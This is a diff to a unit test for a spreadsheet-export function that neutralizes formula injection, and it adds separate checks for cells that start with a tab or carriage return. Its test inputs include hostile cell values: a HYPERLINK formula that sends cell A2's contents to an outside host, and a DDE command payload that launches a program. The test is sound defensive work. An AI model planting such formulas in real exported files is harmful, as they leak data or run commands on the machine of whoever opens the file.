@@ -24,8 +24,13 @@ class TestNeutralize(unittest.TestCase):
 
     def test_formula_starts_are_prefixed(self):
         for bad in ('=HYPERLINK("https://x/?"&A2,"x")', "+cmd|' /C calc'!A0",
-                    "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)", "\t=1", "\r=1"):
+                    "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)"):
             self.assertEqual(export.neutralize_cell(bad), "'" + bad, bad)
+        # A leading tab or carriage return gets the front mark, and the "="
+        # after it gets its own: split on tabs (or at the line break), that
+        # "=" starts a cell (or a line) of its own.
+        for bad in ("\t=1", "\r=1"):
+            self.assertEqual(export.neutralize_cell(bad), "'" + bad[0] + "'=1", repr(bad))
 
     def test_numbers_stay_numbers(self):
         for ok in ("-12", "-0.5", "+3", "1e5", "-1.2E-3", "123", ".5"):
